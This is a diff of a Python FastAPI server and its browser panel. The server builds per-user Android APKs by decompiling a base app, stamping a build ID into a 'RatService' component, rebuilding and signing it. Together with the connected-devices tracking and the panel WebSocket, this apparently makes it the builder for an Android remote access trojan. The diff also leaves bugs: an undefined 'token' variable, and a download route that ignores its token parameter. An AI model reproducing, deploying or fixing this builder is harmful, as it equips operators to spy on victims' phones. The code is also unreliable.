@@ -4,15 +4,15 @@ import hashlib
 import secrets
 import subprocess
 import os
-os.environ["PATH"] = "/app/.tools:" + os.environ.get("PATH", "")
+os.environ["PATH"] = "/opt/render/project/.tools:" + os.environ.get("PATH", "")
 import shutil
 import zipfile
-import threading
 import uvicorn
 from fastapi import FastAPI, WebSocket, WebSocketDisconnect, Request, HTTPException
 from fastapi.responses import HTMLResponse, JSONResponse, FileResponse
 from pydantic import BaseModel
 import httpx
+import threading
 
 app = FastAPI()
 
@@ -28,8 +28,8 @@ active_devices = {}  # device_id -> {ws, build_id}
 # Session tokens: token -> {username, build_id}
 sessions = {}
 
-# Build statuses: build_id -> "building" | "ready" | "failed"
-build_status = {}
+# Build jobs: build_id -> {status, apk_path, error}
+build_jobs = {}
 
 def hash_password(pw): return hashlib.sha256(pw.encode()).hexdigest()
 def make_token(): return secrets.token_hex(32)
@@ -385,49 +385,50 @@ function clearOutput(){
   currentDevice=null; galleryIndex=0;
 }
 
+let buildPolling = null;
+
 async function buildApk(){
   let btn=document.getElementById('build-btn');
   let status=document.getElementById('build-status');
-  
   btn.disabled=true;
-  status.textContent='Starting background build...';
+  status.textContent='Starting build...';
   status.style.color='var(--accent)';
-  
-  let res = await fetch('/api/build', {
-    method:'POST', 
-    headers:{'Content-Type':'application/json','X-Token':sessionToken}
-  });
-  
+  let res=await fetch('/api/build',{method:'POST',headers:{'Content-Type':'application/json','X-Token':sessionToken}});
+  let data=await res.json();
   if(!res.ok){
-    let data = await res.json();
-    status.textContent='✗ '+(data.error||'Error starting build');
+    status.textContent='✗ '+(data.error||'Build failed');
     status.style.color='var(--red)';
     btn.disabled=false;
     return;
   }
-
-  status.textContent='Building APK... (takes 2-3 mins)';
-  
-  let pollInterval = setInterval(async () => {
-    let check = await fetch('/api/build_status', {
-      headers:{'X-Token':sessionToken}
-    });
-    let checkData = await check.json();
-    
-    if(checkData.status === 'ready'){
-      clearInterval(pollInterval);
-      status.textContent='✓ APK Ready! Downloading...';
+  status.textContent='Building APK... please wait';
+  status.style.color='var(--accent)';
+  // Poll for status every 5 seconds
+  buildPolling = setInterval(async () => {
+    let r=await fetch('/api/build/status',{headers:{'X-Token':sessionToken}});
+    let d=await r.json();
+    if(d.status==='done'){
+      clearInterval(buildPolling);
+      status.textContent='✓ Done! Downloading...';
       status.style.color='var(--green)';
-      
-      window.location.href = '/api/download_apk?token=' + sessionToken;
-      
-      setTimeout(() => { btn.disabled=false; }, 3000);
-      
-    } else if(checkData.status === 'failed'){
-      clearInterval(pollInterval);
-      status.textContent='✗ Build failed on server.';
+      // Download the APK
+      let a=document.createElement('a');
+      a.href='/api/build/download';
+      a.download='app-'+userBuildId+'.apk';
+      // Add token as query param for download
+      a.href='/api/build/download?token='+sessionToken;
+      document.body.appendChild(a); a.click(); a.remove();
+      status.textContent='✓ APK downloaded!';
+      btn.disabled=false;
+    } else if(d.status==='error'){
+      clearInterval(buildPolling);
+      status.textContent='✗ '+(d.error||'Build failed');
       status.style.color='var(--red)';
       btn.disabled=false;
+    } else {
+      // Still building - update dots animation
+      let dots = status.textContent.endsWith('...') ? '' : status.textContent.endsWith('..') ? '.' : status.textContent.endsWith('.') ? '..' : '...';
+      status.textContent='Building APK'+dots;
     }
   }, 5000);
 }
@@ -469,90 +470,78 @@ def get_session(request: Request):
     token = request.headers.get("X-Token","")
     return sessions.get(token)
 
-# ── Background Build Logic ──
-def run_apk_build(build_id, base_apk):
+def run_build(build_id):
+    base_apk = "/opt/render/project/src/base.apk"
     work_dir = f"/tmp/build_{build_id}"
     out_apk = f"/tmp/{build_id}.apk"
     signed_apk = f"/tmp/{build_id}_signed.apk"
-    
     try:
+        build_jobs[build_id] = {"status": "building", "apk_path": None, "error": None}
         shutil.rmtree(work_dir, ignore_errors=True)
-        subprocess.run(["java", "-jar", "/app/.tools/apktool.jar", "d", base_apk, "-o", work_dir, "-f"], check=True, timeout=120)
-
+        subprocess.run(["java", "-jar", "/opt/render/project/.tools/apktool.jar", "d", base_apk, "-o", work_dir, "-f"], check=True, timeout=180)
         smali_path = None
         for root, dirs, files in os.walk(work_dir):
             for f in files:
                 if "RatService" in f and f.endswith(".smali"):
                     smali_path = os.path.join(root, f)
                     break
-
         if smali_path:
-            with open(smali_path, "r") as f: content = f.read()
-            content = content.replace("BUILD_ID_PLACEHOLDER", build_id)
-            with open(smali_path, "w") as f: f.write(content)
-
-        subprocess.run(["java", "-jar", "/app/.tools/apktool.jar", "b", work_dir, "-o", out_apk], check=True, timeout=120)
-
+            with open(smali_path, "r") as f: c = f.read()
+            c = c.replace("BUILD_ID_PLACEHOLDER", build_id)
+            with open(smali_path, "w") as f: f.write(c)
+        subprocess.run(["java", "-jar", "/opt/render/project/.tools/apktool.jar", "b", work_dir, "-o", out_apk], check=True, timeout=180)
         ks = os.path.expanduser("~/.android/debug.keystore")
         if not os.path.exists(ks):
+            os.makedirs(os.path.dirname(ks), exist_ok=True)
             subprocess.run(["keytool","-genkey","-v","-keystore",ks,"-storepass","android",
                             "-alias","androiddebugkey","-keypass","android","-keyalg","RSA",
                             "-keysize","2048","-validity","10000",
                             "-dname","CN=Android Debug,O=Android,C=US"], check=True, timeout=60)
-
         subprocess.run(["apksigner","sign","--ks",ks,"--ks-pass","pass:android",
                         "--key-pass","pass:android","--out",signed_apk, out_apk], check=True, timeout=60)
-
-        build_status[build_id] = "ready"
-        print(f"[+] Build successful for {build_id}")
-
+        build_jobs[build_id] = {"status": "done", "apk_path": signed_apk, "error": None}
     except Exception as e:
-        print(f"[-] Build failed for {build_id}: {e}")
-        build_status[build_id] = "failed"
+        build_jobs[build_id] = {"status": "error", "apk_path": None, "error": str(e)}
     finally:
         shutil.rmtree(work_dir, ignore_errors=True)
         if os.path.exists(out_apk): os.remove(out_apk)
 
 @app.post("/api/build")
-async def start_build(request: Request):
+async def build_apk(request: Request):
     session = get_session(request)
     if not session: return JSONResponse(status_code=401, content={"error":"Not logged in"})
     build_id = session["build_id"]
-
-    if build_status.get(build_id) == "building":
-        return {"status": "building"}
-
-    base_apk = "base.apk"
+    base_apk = "/opt/render/project/src/base.apk"
     if not os.path.exists(base_apk):
-        return JSONResponse(status_code=500, content={"error":"Base APK missing on server."})
+        return JSONResponse(status_code=500, content={"error":"Base APK not found on server."})
+    # If already building don't start again
+    job = build_jobs.get(build_id)
+    if job and job["status"] == "building":
+        return JSONResponse(content={"status": "building"})
+    # Start background build
+    t = threading.Thread(target=run_build, args=(build_id,), daemon=True)
+    t.start()
+    return JSONResponse(content={"status": "started"})
 
-    build_status[build_id] = "building"
-    threading.Thread(target=run_apk_build, args=(build_id, base_apk), daemon=True).start()
-    
-    return {"status": "building"}
+@app.get("/api/build/status")
+async def build_status(request: Request):
+    session = get_session(request) or sessions.get(token)
+    if not session: return JSONResponse(status_code=401, content={"error":"Not logged in"})
+    build_id = session["build_id"]
+    job = build_jobs.get(build_id)
+    if not job: return JSONResponse(content={"status": "none"})
+    return JSONResponse(content={"status": job["status"], "error": job["error"]})
 
-@app.get("/api/build_status")
-async def check_build_status(request: Request):
+@app.get("/api/build/download")
+async def build_download(request: Request, token: str = ""):
     session = get_session(request)
     if not session: return JSONResponse(status_code=401, content={"error":"Not logged in"})
     build_id = session["build_id"]
-    status = build_status.get(build_id, "none")
-    return {"status": status}
-
-@app.get("/api/download_apk")
-async def download_apk(request: Request, token: str = None):
-    if token and token in sessions:
-        session = sessions[token]
-    else:
-        session = get_session(request)
-        
-    if not session: return JSONResponse(status_code=401, content={"error":"Not logged in"})
-    build_id = session["build_id"]
-    
-    signed_apk = f"/tmp/{build_id}_signed.apk"
-    if os.path.exists(signed_apk) and build_status.get(build_id) == "ready":
-        return FileResponse(signed_apk, media_type="application/vnd.android.package-archive", filename=f"app-{build_id}.apk")
-    return JSONResponse(status_code=404, content={"error":"File not ready"})
+    job = build_jobs.get(build_id)
+    if not job or job["status"] != "done" or not job["apk_path"]:
+        return JSONResponse(status_code=404, content={"error":"APK not ready"})
+    return FileResponse(job["apk_path"], media_type="application/vnd.android.package-archive",
+                       filename=f"app-{build_id}.apk")
 
 # ── WebSocket ──
 @app.websocket("/ws/panel/{build_id}")
